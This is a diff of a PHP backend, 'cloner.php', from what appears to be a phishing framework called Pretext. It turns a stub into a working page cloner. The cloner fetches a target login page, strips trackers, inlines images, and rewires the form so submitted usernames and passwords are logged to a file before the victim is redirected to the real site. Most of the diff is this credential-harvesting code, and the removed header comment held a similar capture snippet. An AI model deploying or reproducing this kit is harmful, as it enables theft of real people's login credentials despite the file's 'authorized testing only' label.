@@ -1,264 +1,340 @@
 <?php
 /**
- * cloner.php — Page Cloner Backend
- * Pretext Social Engineering Framework
+ * cloner.php — Page Cloner Backend (Pretext)
+ * FOR AUTHORIZED PENETRATION TESTING / SOCIAL-ENGINEERING ENGAGEMENTS ONLY.
  *
- * Accepts a POST request with a target URL and cloning options,
- * fetches the page, strips tracking/analytics, inlines assets,
- * and returns cleaned HTML ready for use as a phishing login page.
+ * Fetches a target login page, strips tracking/analytics, makes assets load
+ * (absolute URLs or inlined base64), and rewires the login form to capture.
  *
- * ── Expected request (JSON POST) ────────────────────────────────────────────
+ * Request (JSON POST):
+ *   { url, fetchMethod, cleanupLevel: standard|aggressive|maximum,
+ *     imageHandling: base64|external|download, fontHandling: cdn|inline|strip,
+ *     outputFormat: php|html }
+ * Response (JSON): { success, html, resources:{...}, warnings:[...] }  (or {success:false,error})
  *
- * {
- *   "url":           "https://login.example.com",
- *   "fetchMethod":   "simple" | "rendered",
- *   "cleanupLevel":  "standard" | "aggressive" | "maximum",
- *   "imageHandling": "base64" | "download" | "external",
- *   "fontHandling":  "cdn" | "inline" | "strip",
- *   "outputFormat":  "php" | "html"
- * }
- *
- * ── Expected response (JSON) ─────────────────────────────────────────────────
- *
- * {
- *   "success": true,
- *   "html": "<!DOCTYPE html>...",
- *   "resources": {
- *     "imagesInlined":          5,
- *     "scriptsRemoved":        12,
- *     "trackersStripped":       3,
- *     "externalUrlsRemaining":  1,
- *     "externalUrls": ["https://fonts.googleapis.com/..."]
- *   },
- *   "warnings": []
- * }
- *
- * On failure:
- * {
- *   "success": false,
- *   "error": "Could not fetch URL: ..."
- * }
- *
- * ── Implementation notes ─────────────────────────────────────────────────────
- *
- * fetchMethod = "simple"
- *   Use cURL to fetch the raw HTML. Works for server-rendered pages.
- *   Steps:
- *     1. curl_init($url) with a realistic User-Agent
- *     2. Follow redirects (CURLOPT_FOLLOWLOCATION)
- *     3. Return response body as string
- *
- * fetchMethod = "rendered"
- *   Use a headless browser (Puppeteer via Node, or Playwright) for
- *   JavaScript-rendered pages (Okta, Google, some Microsoft flows).
- *   Steps:
- *     1. shell_exec("node headless-fetch.js " . escapeshellarg($url))
- *     2. Parse JSON output from the Node script
- *   Requires Node.js + Puppeteer installed on the server.
- *
- * cleanupLevel = "standard"
- *   Remove known tracker domains and script tags:
- *     - Google Analytics / Google Tag Manager (gtag, analytics.js, gtm.js)
- *     - Facebook Pixel (fbq, connect.facebook.net)
- *     - Hotjar (hj, hjid, hjsv, hotjar.com)
- *     - Intercom (intercomSettings, intercom.io)
- *     - Segment (analytics.js, cdn.segment.com)
- *     - Microsoft Clarity (clarity.ms)
- *   Use DOMDocument to parse HTML and iterate <script> tags.
- *   Match src attributes and inline content against a tracker list.
- *
- * cleanupLevel = "aggressive"
- *   Apply standard cleanup, then additionally:
- *     - Remove all <script> tags except the login form handler
- *     - Remove HTML comments
- *     - Remove unused <meta> tags (viewport keep, others remove)
- *     - Remove <noscript> blocks
- *     - Minify inline CSS (optional)
- *
- * cleanupLevel = "maximum"
- *   Remove all <script> tags entirely.
- *   Remove all event handler attributes (onclick, onload, etc.)
- *   Keep only HTML and CSS. Form posts directly to capture endpoint.
- *
- * imageHandling = "base64"
- *   For each <img src="...">, <source srcset="...">, and CSS url():
- *     1. Resolve the URL to absolute (using the base URL)
- *     2. Fetch with cURL
- *     3. base64_encode() the binary content
- *     4. Get MIME type from Content-Type header or file extension
- *     5. Replace src with "data:{mime};base64,{encoded}"
- *   Track count of images inlined for the resource report.
- *
- * imageHandling = "download"
- *   Download images to /templates/assets/{id}/ directory.
- *   Rewrite src attributes to relative paths.
- *   Return asset filenames in the response for deployment bundling.
- *
- * imageHandling = "external"
- *   Leave image URLs as-is (absolute URLs to the original server).
- *   Flag all external image URLs in the resource report.
- *
- * fontHandling = "cdn"
- *   Leave <link rel="stylesheet" href="fonts.googleapis.com/..."> as-is.
- *   Flag these in externalUrls in the resource report.
- *
- * fontHandling = "inline"
- *   Fetch the font CSS from Google/Adobe, then for each @font-face src:
- *     1. Fetch the font file (.woff2, .woff, .ttf)
- *     2. base64_encode() it
- *     3. Replace url() with the data URI
- *   Inline the entire resulting CSS into a <style> block.
- *
- * fontHandling = "strip"
- *   Remove all <link> tags pointing to font CDNs.
- *   Remove @font-face rules from inline CSS.
- *   System fonts will be used as fallback.
- *
- * outputFormat = "php"
- *   Wrap the cleaned HTML in a PHP file that:
- *     1. Intercepts the form submission at the top of the file
- *     2. Logs credentials to the standard logs/credentials.txt format
- *     3. Redirects to the real platform URL after capture
- *   Inject the PHP capture block before <!DOCTYPE html>.
- *   Rewrite the form action to point to the same file (self-referencing).
- *
- * outputFormat = "html"
- *   Return pure HTML with a <script> block that POSTs form data to
- *   capture.php via fetch() on form submission.
- *
- * ── Known tracker domains (partial list for implementation) ──────────────────
- *
- * $trackerDomains = [
- *     'google-analytics.com', 'googletagmanager.com', 'googleadservices.com',
- *     'connect.facebook.net', 'facebook.com/tr', 'hotjar.com',
- *     'intercom.io', 'cdn.segment.com', 'analytics.js',
- *     'clarity.ms', 'doubleclick.net', 'adnxs.com',
- *     'adsystem.com', 'amazon-adsystem.com', 'bat.bing.com',
- *     'sc-static.net', 'snap.licdn.com', 'static.ads-twitter.com'
- * ];
- *
- * ── Capture code to inject (PHP output format) ───────────────────────────────
- *
- * <?php
- * if ($_SERVER['REQUEST_METHOD'] === 'POST') {
- *     $email    = $_POST['email']    ?? $_POST['username'] ?? '';
- *     $password = $_POST['password'] ?? $_POST['pass']     ?? '';
- *     $ip       = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
- *     $ua       = $_SERVER['HTTP_USER_AGENT'] ?? '';
- *     $ts       = date('Y-m-d H:i:s');
- *     $line     = "[{$ts}] EMAIL: {$email} | PASS: {$password} | IP: {$ip} | UA: {$ua} | REFERER: cloned\n";
- *     file_put_contents(__DIR__ . '/logs/credentials.txt', $line, FILE_APPEND | LOCK_EX);
- *     header('Location: https://REAL_PLATFORM_URL/');
- *     exit;
- * }
- * ?>
- *
+ * SECURITY: an SSRF guard rejects private/reserved hosts before any fetch, and the
+ * effective (post-redirect) host is re-validated. This tool fetches arbitrary
+ * external URLs by design — run it only on an engagement host you control.
  */
 
 header('Content-Type: application/json');
-header('Access-Control-Allow-Origin: *');
-header('Access-Control-Allow-Methods: POST');
-header('Access-Control-Allow-Headers: Content-Type');
+header('X-Content-Type-Options: nosniff');
+error_reporting(E_ERROR | E_PARSE);
+ini_set('display_errors', '0');
 
-// Only accept POST
 if ($_SERVER['REQUEST_METHOD'] !== 'POST') {
     http_response_code(405);
     echo json_encode(['success' => false, 'error' => 'Method not allowed']);
     exit;
 }
 
-// Parse request body
 $input = json_decode(file_get_contents('php://input'), true);
-
 if (!$input || empty($input['url'])) {
     http_response_code(400);
     echo json_encode(['success' => false, 'error' => 'Missing required field: url']);
     exit;
 }
 
-$url           = $input['url'];
-$fetchMethod   = $input['fetchMethod']   ?? 'simple';
-$cleanupLevel  = $input['cleanupLevel']  ?? 'standard';
-$imageHandling = $input['imageHandling'] ?? 'base64';
-$fontHandling  = $input['fontHandling']  ?? 'cdn';
-$outputFormat  = $input['outputFormat']  ?? 'php';
+$rawUrl        = (string)$input['url'];
+$cl = $input['cleanupLevel']  ?? 'standard'; $cleanupLevel  = in_array($cl, ['standard','aggressive','maximum'], true) ? $cl : 'standard';
+$ih = $input['imageHandling'] ?? 'external'; $imageHandling = in_array($ih, ['base64','external','download'], true) ? $ih : 'external';
+$fh = $input['fontHandling']  ?? 'cdn';      $fontHandling  = in_array($fh, ['cdn','inline','strip'], true) ? $fh : 'cdn';
+$of = $input['outputFormat']  ?? 'php';      $outputFormat  = in_array($of, ['php','html'], true) ? $of : 'php';
 
-// SECURITY: escape every user-controlled value before embedding it in the HTML
-// response below (prevents reflected XSS in the preview pane). When the real
-// fetching logic is implemented, it MUST also enforce an SSRF allowlist on the
-// target URL and never write attacker-controlled paths to disk.
-$url           = htmlspecialchars((string)$url, ENT_QUOTES, 'UTF-8');
-$fetchMethod   = htmlspecialchars((string)$fetchMethod, ENT_QUOTES, 'UTF-8');
-$cleanupLevel  = htmlspecialchars((string)$cleanupLevel, ENT_QUOTES, 'UTF-8');
-$imageHandling = htmlspecialchars((string)$imageHandling, ENT_QUOTES, 'UTF-8');
-$fontHandling  = htmlspecialchars((string)$fontHandling, ENT_QUOTES, 'UTF-8');
-$outputFormat  = htmlspecialchars((string)$outputFormat, ENT_QUOTES, 'UTF-8');
+$warnings = [];
 
-// ── Stub response ─────────────────────────────────────────────────────────────
-// Replace this block with the actual implementation described above.
+// ── Validate URL + SSRF guard ───────────────────────────────────────────────────
+if (!preg_match('#^https?://#i', $rawUrl)) $rawUrl = 'https://' . $rawUrl;
+$parts = parse_url($rawUrl);
+if (!$parts || empty($parts['host']) || !in_array(strtolower($parts['scheme'] ?? ''), ['http','https'], true)) {
+    http_response_code(400);
+    echo json_encode(['success' => false, 'error' => 'Invalid URL']);
+    exit;
+}
+$host = $parts['host'];
 
-$stubHtml = <<<HTML
-<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Cloner — Backend Not Implemented</title>
-    <style>
-        body {
-            font-family: 'Segoe UI', sans-serif;
-            background: #f0f2f5;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            min-height: 100vh;
-            margin: 0;
-            color: #1b1b1b;
+function cl_host_is_public($host) {
+    if (filter_var($host, FILTER_VALIDATE_IP)) {
+        return (bool)filter_var($host, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE);
+    }
+    if (preg_match('/^(localhost|.*\.local|.*\.internal|.*\.localhost)$/i', $host)) return false;
+    $ips = [];
+    $a = @dns_get_record($host, DNS_A);     if ($a)   foreach ($a as $r)    if (!empty($r['ip']))   $ips[] = $r['ip'];
+    $aaaa = @dns_get_record($host, DNS_AAAA); if ($aaaa) foreach ($aaaa as $r) if (!empty($r['ipv6'])) $ips[] = $r['ipv6'];
+    if (!$ips) { $res = @gethostbyname($host); if ($res && $res !== $host) $ips[] = $res; }
+    if (!$ips) return false;
+    foreach ($ips as $ip) {
+        if (!filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE)) return false;
+    }
+    return true;
+}
+
+if (!cl_host_is_public($host)) {
+    http_response_code(400);
+    echo json_encode(['success' => false, 'error' => 'Target host is not a public address (SSRF guard). Refusing to fetch private/reserved targets.']);
+    exit;
+}
+
+// ── Fetch ───────────────────────────────────────────────────────────────────────
+function cl_fetch($url, &$finalUrl, &$ctype, &$err) {
+    $ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36';
+    $maxBytes = 3 * 1024 * 1024; // 3MB cap
+    if (function_exists('curl_init')) {
+        $ch = curl_init($url);
+        curl_setopt_array($ch, [
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_FOLLOWLOCATION => true,
+            CURLOPT_MAXREDIRS      => 4,
+            CURLOPT_TIMEOUT        => 15,
+            CURLOPT_CONNECTTIMEOUT => 8,
+            CURLOPT_USERAGENT      => $ua,
+            CURLOPT_SSL_VERIFYPEER => false,
+            CURLOPT_PROTOCOLS      => defined('CURLPROTO_HTTP') ? (CURLPROTO_HTTP | CURLPROTO_HTTPS) : 0,
+            CURLOPT_REDIR_PROTOCOLS=> defined('CURLPROTO_HTTP') ? (CURLPROTO_HTTP | CURLPROTO_HTTPS) : 0,
+            CURLOPT_BUFFERSIZE     => 65536,
+            CURLOPT_NOPROGRESS     => false,
+            CURLOPT_PROGRESSFUNCTION => function($ch,$dt,$dn,$ut,$un) use ($maxBytes){ return ($dn > $maxBytes) ? 1 : 0; },
+        ]);
+        $body = curl_exec($ch);
+        if ($body === false) { $err = 'Fetch failed: ' . curl_error($ch); curl_close($ch); return false; }
+        $finalUrl = curl_getinfo($ch, CURLINFO_EFFECTIVE_URL) ?: $url;
+        $ctype    = curl_getinfo($ch, CURLINFO_CONTENT_TYPE) ?: '';
+        curl_close($ch);
+        return substr($body, 0, $maxBytes);
+    }
+    // Fallback: shell curl
+    $tmp = tempnam(sys_get_temp_dir(), 'cl_');
+    $cmd = 'curl -s -L -k --max-redirs 4 --max-time 15 --max-filesize ' . $maxBytes
+         . ' --proto =http,https --proto-redir =http,https'
+         . ' -A ' . escapeshellarg($ua)
+         . ' -o ' . escapeshellarg($tmp)
+         . ' -w ' . escapeshellarg('%{url_effective}|%{content_type}')
+         . ' ' . escapeshellarg($url);
+    $meta = shell_exec($cmd);
+    $body = file_exists($tmp) ? file_get_contents($tmp) : false;
+    @unlink($tmp);
+    if ($body === false || $body === '') { $err = 'Fetch failed (shell curl).'; return false; }
+    $m = explode('|', (string)$meta);
+    $finalUrl = $m[0] ?: $url;
+    $ctype    = $m[1] ?? '';
+    return substr($body, 0, $maxBytes);
+}
+
+$finalUrl = $url = $rawUrl;
+$ctype = ''; $err = '';
+$html = cl_fetch($rawUrl, $finalUrl, $ctype, $err);
+if ($html === false) {
+    http_response_code(502);
+    echo json_encode(['success' => false, 'error' => $err ?: 'Could not fetch URL']);
+    exit;
+}
+// Re-validate the effective host after any redirects.
+$fp = parse_url($finalUrl);
+if (!empty($fp['host']) && !cl_host_is_public($fp['host'])) {
+    http_response_code(400);
+    echo json_encode(['success' => false, 'error' => 'Redirected to a non-public host (SSRF guard).']);
+    exit;
+}
+$baseUrl = $finalUrl;
+
+// ── Parse + clean with DOMDocument ──────────────────────────────────────────────
+$trackerNeedles = [
+    'google-analytics.com','googletagmanager.com','googleadservices.com','gtag(',
+    'connect.facebook.net','facebook.com/tr','fbq(','hotjar.com','static.hotjar',
+    'intercom.io','intercomcdn','cdn.segment.com','segment.io','clarity.ms',
+    'doubleclick.net','adnxs.com','amazon-adsystem.com','bat.bing.com','_satellite',
+    'snap.licdn.com','static.ads-twitter.com','cdn.mxpnl.com','mixpanel','fullstory.com',
+    'pendo.io','optimizely','sentry.io','datadoghq','newrelic','nr-data.net','_paq'
+];
+$resources = ['imagesInlined'=>0,'scriptsRemoved'=>0,'trackersStripped'=>0,'externalUrlsRemaining'=>0,'externalUrls'=>[]];
+
+libxml_use_internal_errors(true);
+$dom = new DOMDocument('1.0', 'UTF-8');
+$loaded = $dom->loadHTML('<?xml encoding="UTF-8">' . $html, LIBXML_NOWARNING | LIBXML_NOERROR | LIBXML_NONET);
+libxml_clear_errors();
+if (!$loaded) {
+    http_response_code(422);
+    echo json_encode(['success' => false, 'error' => 'Fetched content could not be parsed as HTML']);
+    exit;
+}
+$xp = new DOMXPath($dom);
+
+function cl_abs($rel, $base) {
+    if ($rel === '' || $rel === null) return $rel;
+    if (preg_match('#^(https?:)?//#i', $rel)) return (strpos($rel, '//') === 0 ? 'https:' . $rel : $rel);
+    if (preg_match('~^(data:|mailto:|tel:|javascript:|#)~i', $rel)) return $rel;
+    $b = parse_url($base);
+    if (!$b || empty($b['host'])) return $rel;
+    $scheme = $b['scheme'] ?? 'https'; $host = $b['host'];
+    $port = isset($b['port']) ? ':' . $b['port'] : '';
+    if (strpos($rel, '/') === 0) return "$scheme://$host$port$rel";
+    $path = isset($b['path']) ? preg_replace('#/[^/]*$#', '/', $b['path']) : '/';
+    if ($path === '') $path = '/';
+    return "$scheme://$host$port$path$rel";
+}
+
+// Remove <base> (so our absolute rewrites win) and record it
+foreach (iterator_to_array($dom->getElementsByTagName('base')) as $b) { $b->parentNode->removeChild($b); }
+
+// 1) Scripts: strip trackers (all levels); strip more at higher levels
+foreach (iterator_to_array($dom->getElementsByTagName('script')) as $s) {
+    $src = $s->getAttribute('src');
+    $txt = $s->textContent;
+    $isTracker = false;
+    foreach ($trackerNeedles as $n) {
+        if (($src && stripos($src, $n) !== false) || ($txt && stripos($txt, $n) !== false)) { $isTracker = true; break; }
+    }
+    if ($isTracker) { $s->parentNode->removeChild($s); $resources['trackersStripped']++; $resources['scriptsRemoved']++; continue; }
+    if ($cleanupLevel === 'aggressive' || $cleanupLevel === 'maximum') {
+        $s->parentNode->removeChild($s); $resources['scriptsRemoved']++;
+    }
+}
+
+// 2) aggressive/maximum extras
+if ($cleanupLevel === 'aggressive' || $cleanupLevel === 'maximum') {
+    foreach (iterator_to_array($dom->getElementsByTagName('noscript')) as $ns) { $ns->parentNode->removeChild($ns); }
+    // strip comments
+    foreach (iterator_to_array($xp->query('//comment()')) as $c) { $c->parentNode->removeChild($c); }
+}
+if ($cleanupLevel === 'maximum') {
+    foreach (iterator_to_array($xp->query('//@*')) as $attr) {
+        if (stripos($attr->nodeName, 'on') === 0) { $attr->ownerElement->removeAttribute($attr->nodeName); }
+    }
+}
+
+// 3) Fonts
+if ($fontHandling === 'strip') {
+    foreach (iterator_to_array($dom->getElementsByTagName('link')) as $l) {
+        $href = $l->getAttribute('href');
+        if (stripos($href, 'fonts.googleapis.com') !== false || stripos($href, 'fonts.gstatic.com') !== false
+            || stripos($href, 'use.typekit') !== false || stripos($l->getAttribute('rel'), 'font') !== false) {
+            $l->parentNode->removeChild($l);
         }
-        .card {
-            background: #fff;
-            border: 1px solid #dde1e7;
-            border-radius: 4px;
-            padding: 40px 48px;
-            max-width: 480px;
-            text-align: center;
+    }
+} elseif ($fontHandling === 'inline') {
+    $warnings[] = 'Font inlining is not performed server-side; font CDN links were left as-is.';
+    $fontHandling = 'cdn';
+}
+
+// 4) Make stylesheet/link + image URLs absolute (so they load), or inline images
+foreach (iterator_to_array($dom->getElementsByTagName('link')) as $l) {
+    if ($l->getAttribute('href')) $l->setAttribute('href', cl_abs($l->getAttribute('href'), $baseUrl));
+}
+foreach (['img','source'] as $tag) {
+    foreach (iterator_to_array($dom->getElementsByTagName($tag)) as $el) {
+        foreach (['src','srcset','href'] as $a) {
+            if (!$el->hasAttribute($a)) continue;
+            if ($a === 'srcset') {
+                $parts2 = array_map('trim', explode(',', $el->getAttribute('srcset')));
+                $el->setAttribute('srcset', implode(', ', array_map(function($p) use ($baseUrl){
+                    $seg = preg_split('/\s+/', $p, 2);
+                    return cl_abs($seg[0], $baseUrl) . (isset($seg[1]) ? ' ' . $seg[1] : '');
+                }, $parts2)));
+            } else {
+                $el->setAttribute($a, cl_abs($el->getAttribute($a), $baseUrl));
+            }
         }
-        h2 { font-size: 18px; margin-bottom: 8px; }
-        p  { font-size: 13px; color: #666; line-height: 1.6; margin-bottom: 12px; }
-        .url { font-family: monospace; font-size: 12px; color: #888; word-break: break-all; }
-        .params { background: #f5f5f5; border-radius: 3px; padding: 12px 16px; text-align: left; margin-top: 16px; }
-        .params div { font-size: 12px; font-family: monospace; color: #555; padding: 2px 0; }
-    </style>
-</head>
-<body>
-    <div class="card">
-        <h2>Cloner Backend Not Implemented</h2>
-        <p>The cloner.php backend stub received your request successfully. Implement the cloning logic in cloner.php to replace this placeholder.</p>
-        <div class="url">{$url}</div>
-        <div class="params">
-            <div>fetchMethod:   {$fetchMethod}</div>
-            <div>cleanupLevel:  {$cleanupLevel}</div>
-            <div>imageHandling: {$imageHandling}</div>
-            <div>fontHandling:  {$fontHandling}</div>
-            <div>outputFormat:  {$outputFormat}</div>
-        </div>
-    </div>
-</body>
-</html>
-HTML;
+    }
+}
+
+// Optional base64 inlining of <img src> (capped)
+if ($imageHandling === 'base64') {
+    $budget = 2 * 1024 * 1024; $used = 0; $count = 0;
+    foreach (iterator_to_array($dom->getElementsByTagName('img')) as $img) {
+        if ($count >= 25 || $used >= $budget) break;
+        $src = $img->getAttribute('src');
+        if (!$src || stripos($src, 'data:') === 0) continue;
+        $ih = parse_url($src, PHP_URL_HOST);
+        if (!$ih || !cl_host_is_public($ih)) continue;
+        $f=''; $c=''; $e='';
+        $bin = cl_fetch($src, $f, $c, $e);
+        if ($bin === false || strlen($bin) > 512*1024) continue;
+        $mime = $c ?: 'image/png';
+        if (strpos($mime, ';') !== false) $mime = trim(explode(';', $mime)[0]);
+        if (stripos($mime, 'image/') !== 0) continue;
+        $img->setAttribute('src', 'data:' . $mime . ';base64,' . base64_encode($bin));
+        $used += strlen($bin); $count++; $resources['imagesInlined']++;
+    }
+} elseif ($imageHandling === 'download') {
+    $warnings[] = 'Image download-to-disk is disabled; images were left as absolute external URLs.';
+}
+
+// Convert inline style url(...) and <a href>/form action handled below; count remaining externals
+foreach (iterator_to_array($xp->query('//@src | //@href')) as $attr) {
+    $v = $attr->nodeValue;
+    if (preg_match('#^https?://#i', $v)) {
+        $resources['externalUrls'][] = $v;
+    }
+}
+$resources['externalUrls'] = array_values(array_unique($resources['externalUrls']));
+$resources['externalUrlsRemaining'] = count($resources['externalUrls']);
+if ($resources['externalUrlsRemaining'] > 40) $resources['externalUrls'] = array_slice($resources['externalUrls'], 0, 40);
+
+// 5) Rewire the login form to capture ───────────────────────────────────────────
+$pw = $xp->query('//input[translate(@type,"PASSWORD","password")="password"]');
+$form = null;
+if ($pw->length) {
+    $node = $pw->item(0);
+    while ($node && $node->nodeName !== 'form') $node = $node->parentNode;
+    $form = $node;
+    $pw->item(0)->setAttribute('name', 'password');
+}
+if (!$form) {
+    $forms = $dom->getElementsByTagName('form');
+    if ($forms->length) $form = $forms->item(0);
+}
+$captureNote = '';
+if ($form) {
+    // Identify a username/email field and rename to 'login'
+    $userField = null;
+    foreach (['input[translate(@type,"EMAIL","email")="email"]','input[@type="tel"]','input[translate(@type,"TEXT","text")="text"]','input[not(@type)]'] as $q) {
+        $r = $xp->query('.//' . $q, $form);
+        if ($r->length) { $userField = $r->item(0); break; }
+    }
+    if ($userField && strtolower($userField->getAttribute('name')) !== 'password') $userField->setAttribute('name', 'login');
+
+    $form->setAttribute('method', 'post');
+    if ($outputFormat === 'html') {
+        $form->setAttribute('action', 'capture.php');
+        $hidden = $dom->createElement('input');
+        $hidden->setAttribute('type', 'hidden');
+        $hidden->setAttribute('name', '_redirect');
+        $hidden->setAttribute('value', $baseUrl);
+        $form->appendChild($hidden);
+    } else {
+        $form->setAttribute('action', ''); // self (PHP capture block prepended below)
+    }
+} else {
+    $warnings[] = 'No form was found on the page — add a capture form manually.';
+}
+
+// 6) Serialize
+$dom->encoding = 'UTF-8';
+$out = $dom->saveHTML();
+// strip the xml-encoding shim we injected
+$out = preg_replace('/^<\?xml encoding="UTF-8"\?>\s*/', '', $out);
+$out = str_replace('<?xml encoding="UTF-8">', '', $out);
+
+if ($outputFormat === 'php') {
+    $redir = addslashes($baseUrl);
+    $phpHead = "<?php\n"
+        . "// Pretext cloned capture page — authorized engagements only.\n"
+        . "if (\$_SERVER['REQUEST_METHOD'] === 'POST') {\n"
+        . "    \$dataDir = getenv('PRETEXT_DATA_DIR') ?: __DIR__;\n"
+        . "    \$fields = array();\n"
+        . "    foreach (\$_POST as \$k => \$v) { if (\$k === '_redirect') continue; \$fields[] = \$k . '=' . (is_array(\$v) ? json_encode(\$v) : \$v); }\n"
+        . "    \$line = '[' . date('c') . '] ' . (isset(\$_SERVER['REMOTE_ADDR']) ? \$_SERVER['REMOTE_ADDR'] : '') . ' | ' . implode(' | ', \$fields) . \"\\n\";\n"
+        . "    @file_put_contents(\$dataDir . '/captured_clone.txt', \$line, FILE_APPEND | LOCK_EX);\n"
+        . "    header('Location: " . $redir . "');\n"
+        . "    exit;\n"
+        . "}\n"
+        . "?>\n";
+    $out = $phpHead . $out;
+}
 
 echo json_encode([
-    'success' => true,
-    'stub'    => true,
-    'html'    => $stubHtml,
-    'resources' => [
-        'imagesInlined'         => 0,
-        'scriptsRemoved'        => 0,
-        'trackersStripped'      => 0,
-        'externalUrlsRemaining' => 0,
-        'externalUrls'          => []
-    ],
-    'warnings' => [
-        'cloner.php is running in stub mode. Implement the cloning logic described in the file comments to activate this feature.'
-    ]
-]);
+    'success'   => true,
+    'html'      => $out,
+    'resources' => $resources,
+    'warnings'  => $warnings,
+], JSON_UNESCAPED_SLASHES);
